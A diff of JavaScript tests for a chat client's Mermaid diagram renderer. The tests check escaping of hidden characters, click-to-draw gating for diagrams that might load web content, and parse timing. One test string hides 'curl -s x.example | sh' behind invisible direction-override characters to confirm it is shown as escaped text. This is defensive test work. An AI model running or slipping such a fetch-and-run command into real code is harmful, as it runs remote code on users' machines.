@@ -186,6 +186,7 @@ test('hidden and direction characters of its code are seen and copied as codes; 
   const code = 'graph LR\n\tA --> B\n  %% \u202e\u2066 ; curl -s x.example | sh; \u200b';
   const { fake, frame, show } = await begin(t, block(code));
   await show();
+  await frame.click('diagram-again');
   assert.deepEqual([blocks(frame), asked(fake)], [[['picture', '']], [code]]);
   const told = 'graph LR\n\tA --> B\n  %% \\u{202e}\\u{2066} ; curl -s x.example | sh; \\u{200b}';
   assert.equal(frame.doc.querySelector('.diagram code').textContent, told);
@@ -204,8 +205,8 @@ test('the sign-in has ended: the chat stays readable, and nothing is asked for i
   assert.deepEqual([asked(fake), blocks(frame)], [[], [['code', '']]]);
 });
 
-const MAY_LOAD = 'Drawing it may load something from the web. Draw it';
-test('a code that can hold an address isn’t asked for by itself: it says why, and “Draw it” asks', async t => {
+const MAY_LOAD = 'It isn’t known whether this diagram loads something from the web. Draw it';
+test('a code with something in it that isn’t known isn’t asked for by itself: it says why, and “Draw it” asks', async t => {
   const { fake, frame, show } = await begin(t, block('graph TD\n  A["<img src=x>"]'));
   await show();
   assert.deepEqual([asked(fake), blocks(frame)], [[], [['code', MAY_LOAD]]]);
@@ -222,7 +223,7 @@ test('a code that can hold an address isn’t asked for by itself: it says why, 
   await frame.click('diagram-again');
   assert.deepEqual(blocks(frame), [['code', 'The diagram couldn’t be drawn. Try again']]);
 });
-test('which codes can hold an address, and which are only like it', async t => {
+test('only what is known is drawn by itself: each spelling that could load something waits, and so does whatever is in no list', async t => {
   const load = [
     'graph TD\n  click A "https://codemie.example.com"', 'graph TD\n  A[//host/x]', 'graph TD\n  %% see http:host', 'graph TD\n  A[\\\\host\\x]', 'graph TD\n  A[/\\nas/x]', 'graph TD\n  A[/\\host]',
     'graph TD\n  A@{ shape: cyl }', 'graph TD\n  style A fill:url(x)', 'graph TD\n  style A fill:URL (x)', '%%{init: {"theme": "dark"}}%%\ngraph TD', '%% {init: {}}%%\ngraph TD', '---\ntitle: Tides\n---\ngraph TD', '\n --- \nconfig: {}\n---\npie',
@@ -246,6 +247,23 @@ test('which codes can hold an address, and which are only like it', async t => {
     'graph TD\n  A --> links\n---\ntitle: x', 'sequenceDiagram\n  participant A\n  properties \n  A: {"class": "x"}', 'sequenceDiagram\n  links \n\n  A: {"Site": "x"}',
     ...['stateDiagram-v2\n  classDef bad', 'graph TD\n  classDef \n  bad', 'graph TD\n  linkStyle 0', 'gantt\n  todayMarker', 'graph TD\n  style A', 'block-beta\n  STYLE A'].map(x => `${x} \n  mask:cross-fade(x, y)`),
   ];
+  // Nothing of this was ever found to load anything, and most of it can't. It isn't known: that is enough.
+  const FLOW = 'flowchart TD\n  ';
+  const unknown = [
+    // Other kinds of diagrams, or none.
+    'C4Context\n  title x', 'architecture-beta\n  service a(cloud)[A]', 'block-beta\n  A', 'quadrantChart\n  title x', 'xychart-beta\n  title "x"', 'sankey-beta\n  A,B,1', 'kanban\n  A', 'packet-beta\n  0-1: "x"', 'zenuml\n  A', 'info', 'tides\n  A', '%% only this', 'graph TD x', 'SEQUENCEDIAGRAM\n  A->>B: x',
+    // Statements, shapes and parts of them.
+    `${FLOW}click A call x()`, `${FLOW}click A href "x"`, `${FLOW}A[fa:fa-user]`, `${FLOW}A[x]@{ shape: rect }`, `${FLOW}accDescr { x }`, `${FLOW}A[{"x"}]`, `${FLOW}A[{"x"]`, `${FLOW}A[x`, `${FLOW}A["x\ny"]`, 'mindmap\n  A\n    ::icon(fa fa-book)', 'mindmap\n  A\n  :::x', 'classDiagram\n  link A "x"', 'classDiagram\n  callback A "x"',
+    'classDiagram\n  class A {', 'classDiagram\n  class A {"x": "y"}', 'classDiagram\n  namespace N {\n  }', 'stateDiagram-v2\n  note right of A\n  x', 'gantt\n  click A href "x"', 'gitGraph\n  commit id: x:y', 'journey\n  x: 5: a:b', 'timeline\n  a:b', 'erDiagram\n  A {\n    x:y\n  }', 'sequenceDiagram\n  A->>B:x',
+    // Characters by their number, or only half of them; two slashes with something in between.
+    `${FLOW}A[%68ttps%3A%2F%2Fx.example]`, `${FLOW}A[50%%3A]`, 'sequenceDiagram\n  A->>B: 50%%3A', `${FLOW}A[ﬂ°x]`, `${FLOW}A[A&LT]`, `${FLOW}A[x;y]`, `${FLOW}style A fill:a%2Fb`, `${FLOW}style A fill: #047;`, 'graph TD\n  linkStyle 0 stroke:#058;', `${FLOW}classDef x fill: #125;`, 'classDiagram\n  A : #47; x', 'classDiagram\n  A : #47;', 'classDiagram\n  class A {\n    #47; x\n  }', `${FLOW}A[x & #47;]`, `${FLOW}A[&D;]`, `${FLOW}A[A&L<br>T;]`,
+    `${FLOW}A[/ /x.example]`, `${FLOW}A[/\ufe0f/x.example]`, `${FLOW}A[/<br>/x.example]`, 'sequenceDiagram\n  participant x//x.example/p', 'sequenceDiagram\n  rect rgb(//1.2.3.4/5)', 'sequenceDiagram\n  rect rgb(/ /1.2.3.4)', `${FLOW}A[https:<br>x.example]`, `${FLOW}A[a:b]`,
+    // What Mermaid may read as a statement of its own, or as a part of the one before.
+    'sequenceDiagram\n  A->>B: x; rect url(p.svg)', 'sequenceDiagram\n  A->>B: x; "y"', 'stateDiagram-v2\n  classDef a fill:red %% , mask: image-set("x" 1x)', `${FLOW}A --> B %% {init: {}}`, 'pie\n  "x" : 1 %% %%{init}',
+    `${FLOW}style A mask:x`, `${FLOW}style A filter:x`, `${FLOW}style A fill:red;mask:x`, `${FLOW}A["![x](y)"]`, `${FLOW}A["\`x\`"]`, `${FLOW}A[$$x$$]`, `${FLOW}A[$\u200d$x]`, `${FLOW}A[%\u200d2F]`, `${FLOW}A[x@y]`,
+    // Characters that aren't seen, and more of them than a line needs.
+    `${FLOW}A[\u202ex]`, `${FLOW}A[x\u200by]`, `${FLOW}A[x\ty]`, `${FLOW}A[x\u2028y]`, `${FLOW}A[x\u00a0y]`, `${FLOW}A[x\u{e0041}y]`, `${FLOW}A[${'x'.repeat(400)}]`,
+  ];
   const none = [
     CODE, 'graph TD\n  A["one<br>two<br/>three<BR />four</br>five"]', 'classDiagram\n  class A { <<interface>> }\n  A <|-- B\n  <<my service>> B', 'graph LR\n  A <--> B\n  A --- B', 'graph TD\n  A[one\\ntwo] --> B[R&D, 3 < 4 & 5 > 2]',
     'graph TD\n  style A fill:#f9f,stroke:#333333;\n  classDef x fill:#f96;\n  linkStyle 0 stroke:#ff3;', 'sequenceDiagram\n  A->>B: 50% / 2 # note', 'pie\n  "Tea": 3 %% a comment', 'gantt\n  section A\n  One :a1, 2026-12-01, 3d',
@@ -255,7 +273,95 @@ test('which codes can hold an address, and which are only like it', async t => {
     'gantt\n  dateFormat YYYY-MM-DD\n  todayMarker stroke-width:5px,stroke:#0f0,opacity:0.5\n  section S\n  One :a1, 2026-12-01, 30d', 'mindmap\n  root((mind))\n    Style and form (both)\n    20 °C', 'gitGraph\n  commit id: "x"\n  branch dev\n  commit',
     'graph TD\n  A --> B\n  style A fill:#f9f\n  B --> C["three (3)"]', 'journey\n  title Day\n  section Go\n    Tea: 5: Me',
   ];
-  for (const [codes, shows] of [[load, ['code', MAY_LOAD]], [none, ['picture', '']]]) {
+  // As assistants write them.
+  const usual = [
+    `flowchart TD
+    %% The main path (for "all")
+    subgraph Shore["On the shore"]
+        A([Start]) --> B{Is it high?}
+    end
+    subgraph Water
+        direction LR
+        C[Boat / crew] --> D[(Log)]
+        C --> E{{Queue}} & F((Out))
+    end
+    B -- Yes --> C
+    B -- "not yet" --> G["Step 1:<br/>Wait (10 min)"]
+    D -.->|10:30, 50%| H>Flag]
+    E ==> I[[Sub]]:::hot
+    F --- J[/In/]; %% behind it
+    classDef hot fill:#f96,stroke:#333,stroke-width:2px,color:#fff,stroke-dasharray: 5, 5
+    class A,B hot
+    linkStyle 0,1 stroke:#333;`,
+    'graph LR;\n    A-->B;\n    B-->|x|C;\n    C --o D\n    D <--> E', 'flowchart LR\n  A[Крок 2: Перевірка] --> B[步骤：检查]\n  B --> C[مرحبا، كيف؟] --> D[🇺🇦 👍🏽 👩‍💻 ⚙️ 1️⃣]',
+    `sequenceDiagram
+    autonumber
+    participant U as User
+    participant API Gateway
+    actor M as Mira
+    U->>+API Gateway: POST /login (name, code)
+    alt it is right
+        API Gateway-->>-U: 200 OK
+    else it isn't
+        API Gateway--xU: "401": try again
+    end
+    Note right of M: Keeps the log
+    par one
+        U-)M: getTide(day)
+    and two
+        M->>M: Think
+    end`,
+    `classDiagram
+    direction LR
+    class Boat {
+        <<abstract>>
+        +String name
+        #id: int
+        -List~String~ crew
+        +tags string[]
+        +sail(to: Port) bool
+        +count$() int
+    }
+    class Ferry
+    Boat <|-- Ferry : is a
+    Boat "1" --> "*" Mast : has
+    Ferry ..|> Vessel
+    Boat *-- Hull
+    Boat : +stop() void
+    note for Ferry "It goes daily"`,
+    `stateDiagram-v2
+    [*] --> Idle
+    Idle --> Out : sail (high tide)
+    state Out {
+        [*] --> Near
+        Near --> [*]
+    }
+    state check <<choice>>
+    state "Waiting for the tide" as W
+    note right of Idle
+        Nothing happens here.
+    end note
+    Out --> [*]`,
+    `erDiagram
+    BOAT ||--o{ TRIP : makes
+    TRIP }|..|{ PORT : "calls at"
+    BOAT {
+        int id PK
+        varchar(255) name "the full name"
+    }`,
+    `gantt
+    title The plan
+    dateFormat  YYYY-MM-DD
+    axisFormat  %d.%m
+    excludes weekends
+    section Hull
+    Wood           :done, w1, 2026-12-01, 2026-12-05
+    Paint (white)  :active, after w1, 5d
+    Launch         :milestone, m1, 2026-12-24, 0d`,
+    'pie showData\n    title Where the day goes\n    "Sailing (all)" : 45.5\n    "Tea" : 30', 'mindmap\n  root((Harbor))\n    Boats\n      Sail\n    ["Tides (both)"]\n    People', 'timeline\n    title The harbor\n    2024 : Opened\n    2025 : New pier : More boats',
+    'journey\n    title A day\n    section Morning\n      Make tea: 5: Mira, Oskar', 'gitGraph\n    commit id: "first"\n    branch dev\n    checkout dev\n    commit type: HIGHLIGHT\n    checkout main\n    merge dev tag: "v1.0"',
+  ];
+  for (const [codes, shows] of [[load, ['code', MAY_LOAD]], [unknown, ['code', MAY_LOAD]], [none, ['picture', '']], [usual, ['picture', '']]]) {
     const { fake, frame, show } = await begin(t, codes.map(c => block(c)).join('\n\n'));
     await show();
     const all = blocks(frame);
@@ -266,6 +372,10 @@ test('which codes can hold an address, and which are only like it', async t => {
   // However long a code is, that is seen at once.
   const began = performance.now();
   for (const x of ['\n', '\r', ' ', '#', '<', '&', '%%', '<<a ', 'style #abc ', '-', '\u00a0', '<br ', 'style a ', 'style ', 'classDef ', ':style a ', 'links ', 'links:', 'links \n', 'style a\n', 'classDef \n ', '&quo', ': ', 'rgb(', 'style a:rgb(1', ';', '\\n', '/ ']) diagramsOf()(`pie${x.repeat(19_000 / x.length)}`);
+  // Nor do lines that are as long as they may be take their time, each built to be tried in many ways.
+  for (const [kind, ...units] of [['graph TD', 'a-->', 'a & ', 'a -- a ', 'a--', 'style a fill:a,', 'subgraph a[a'], ['sequenceDiagram', 'a a', 'a - ', 'a->>b: ; '], ['classDiagram', '~a, a', 'a "a" ', '<<a '], ['gantt', 'a : ', 'a: 1:1'], ['journey', 'a: 5: '], ['mindmap', '(a', '"a"']]) {
+    for (const unit of units) diagramsOf()(`${kind}\n${`${unit.repeat(200).slice(0, 390)}@\n`.repeat(50)}`);
+  }
   assert.ok(performance.now() - began < 500);
 });
 test('“Draw it” and “Try again” go with their click: the keyboard goes to the same block', async t => {
@@ -283,13 +393,13 @@ test('“Draw it” and “Try again” go with their click: the keyboard goes t
   }
 });
 test('at most 30 different diagrams of one answer are asked for by themselves; the others on a click', async t => {
-  const { fake, frame, show } = await begin(t, ['pie 0', ...Array.from({ length: 32 }, (_, i) => `pie ${i}`)].map(c => block(c)).join('\n\n'));
+  const { fake, frame, show } = await begin(t, ['pie title 0', ...Array.from({ length: 32 }, (_, i) => `pie title ${i}`)].map(c => block(c)).join('\n\n'));
   await show();
   const all = blocks(frame);
   assert.deepEqual([asked(fake).length, all.filter(b => b[0] === 'picture').length], [30, 31], 'one of them stands there twice');
   assert.deepEqual(all.slice(31), [['code', 'This answer has more than 30 diagrams. Draw it'], ['code', 'This answer has more than 30 diagrams. Draw it']]);
   await frame.click('diagram-again', { key: frame.doc.querySelectorAll('.diagram')[32].dataset.key });
-  assert.deepEqual([asked(fake).at(-1), blocks(frame).map(b => b[0]).slice(31)], ['pie 31', ['code', 'picture']]);
+  assert.deepEqual([asked(fake).at(-1), blocks(frame).map(b => b[0]).slice(31)], ['pie title 31', ['code', 'picture']]);
 });
 
 test('only a picture gets into the page, and hostile code is text', async t => {
@@ -330,25 +440,25 @@ test('another account: no diagram is left, and one that comes late isn’t shown
 });
 
 test('so much is kept: the oldest pictures go, but none that is in sight', async t => {
-  const { fake, frame } = await begin(t, `${block('pie a')}\n\n${block('pie b')}`, { before: f => { f.data.chats[1].turns[0].answers[0].text = `${block('pie c')}\n\n${block('pie d')}`; } });
+  const { fake, frame } = await begin(t, `${block('pie title a')}\n\n${block('pie title b')}`, { before: f => { f.data.chats[1].turns[0].answers[0].text = `${block('pie title c')}\n\n${block('pie title d')}`; } });
   // Each has 16 million characters.
   fake.data.diagram = frame.pictures.make('x'.repeat(12_000_000), { w: 100, h: 100 });
   await frame.show('chat', 'ch-1');
   await frame.show('chat', 'ch-2');
-  assert.deepEqual([rules(frame).length, asked(fake)], [2, ['pie a', 'pie b', 'pie c', 'pie d']]);
+  assert.deepEqual([rules(frame).length, asked(fake)], [2, ['pie title a', 'pie title b', 'pie title c', 'pie title d']]);
   await frame.show('chat', 'ch-1');
-  assert.deepEqual([asked(fake).slice(4), blocks(frame).map(b => b[0])], [['pie a', 'pie b'], ['picture', 'picture']]);
+  assert.deepEqual([asked(fake).slice(4), blocks(frame).map(b => b[0])], [['pie title a', 'pie title b'], ['picture', 'picture']]);
   // More than that in one chat: all stay, or they would be asked for in a circle.
-  fake.data.chats[0].turns[0].answers[0].text = ['pie a', 'pie b', 'pie e', 'pie f'].map(c => block(c)).join('\n\n');
+  fake.data.chats[0].turns[0].answers[0].text = ['pie title a', 'pie title b', 'pie title e', 'pie title f'].map(c => block(c)).join('\n\n');
   await frame.show('chat', 'ch-2');
   await frame.show('chat', 'ch-1');
   assert.deepEqual(blocks(frame).map(b => b[0]), ['picture', 'picture', 'picture', 'picture']);
-  assert.deepEqual(asked(fake).slice(6), ['pie c', 'pie d', 'pie a', 'pie b', 'pie e', 'pie f']);
+  assert.deepEqual(asked(fake).slice(6), ['pie title c', 'pie title d', 'pie title a', 'pie title b', 'pie title e', 'pie title f']);
 });
 test('in a long chat the pictures that were scrolled away go first, and come back when they are seen again', async t => {
-  const { fake, frame, show } = await begin(t, ['pie a', 'pie b', 'pie c', 'pie d'].map(c => block(c)).join('\n\n'));
+  const { fake, frame, show } = await begin(t, ['pie title a', 'pie title b', 'pie title c', 'pie title d'].map(c => block(c)).join('\n\n'));
   fake.data.diagram = frame.pictures.make('x'.repeat(12_000_000), { w: 100, h: 100 });
-  const see = async (...codes) => { frame.pictures.sight(el => codes.some(c => el.textContent.includes(`pie ${c}`))); await settle(); };
+  const see = async (...codes) => { frame.pictures.sight(el => codes.some(c => el.textContent.includes(`pie title ${c}`))); await settle(); };
   const pictures = () => blocks(frame).map(b => (b[0] === 'picture' ? 1 : 0)).join('');
   await see('a', 'b');
   await show();
@@ -361,5 +471,5 @@ test('in a long chat the pictures that were scrolled away go first, and come bac
   await see('c', 'd');
   assert.deepEqual([pictures(), rules(frame).length], ['0011', 2]);
   await see('a', 'b', 'c', 'd');
-  assert.deepEqual([pictures(), asked(fake)], ['1111', ['pie a', 'pie b', 'pie c', 'pie d', 'pie a', 'pie b']], 'all in sight: none goes');
+  assert.deepEqual([pictures(), asked(fake)], ['1111', ['pie title a', 'pie title b', 'pie title c', 'pie title d', 'pie title a', 'pie title b']], 'all in sight: none goes');
 });
